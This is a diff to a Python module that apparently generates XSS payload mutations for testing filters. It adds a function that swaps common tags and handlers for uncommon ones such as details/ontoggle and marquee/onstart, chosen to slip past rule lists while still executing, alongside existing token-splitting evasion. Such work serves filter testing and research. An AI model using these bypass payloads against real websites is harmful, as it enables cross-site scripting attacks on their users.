@@ -62,3 +62,23 @@ def split_script_tag(payload: str, rng: random.Random) -> str:
     The exact mechanics depend on the sink, but the regex `<\\s*script` no longer
     matches. Demonstrates token-splitting as an evasion class."""
     return re.sub(r"<\s*script", "<scr<x>ipt", payload, flags=re.IGNORECASE, count=1)
+
+
+# --- extended action space (see registry.EXTENDED_MUTATIONS) ---------------
+
+def alt_tag_vector(payload: str, rng: random.Random) -> str:
+    """Rebuild the XSS using an UNCOMMON tag + event handler:
+    <img onerror=alert(1)>  ->  <details open ontoggle=alert(1)>.
+
+    Many rules enumerate the *common* tags (img/svg/iframe/body) and the *common*
+    handlers (onerror/onload); uncommon ones like details/ontoggle slip through
+    while still executing in a browser."""
+    m = re.search(r"(alert|prompt|confirm)\s*\([^)]*\)", payload, re.IGNORECASE)
+    sink = m.group(0) if m else "alert(1)"
+    tag, evt, extra = rng.choice([
+        ("details", "ontoggle", "open "),
+        ("marquee", "onstart", ""),
+        ("video", "onloadstart", ""),
+        ("xss", "onpointerover", "style=display:block "),
+    ])
+    return f"<{tag} {extra}{evt}={sink}>"
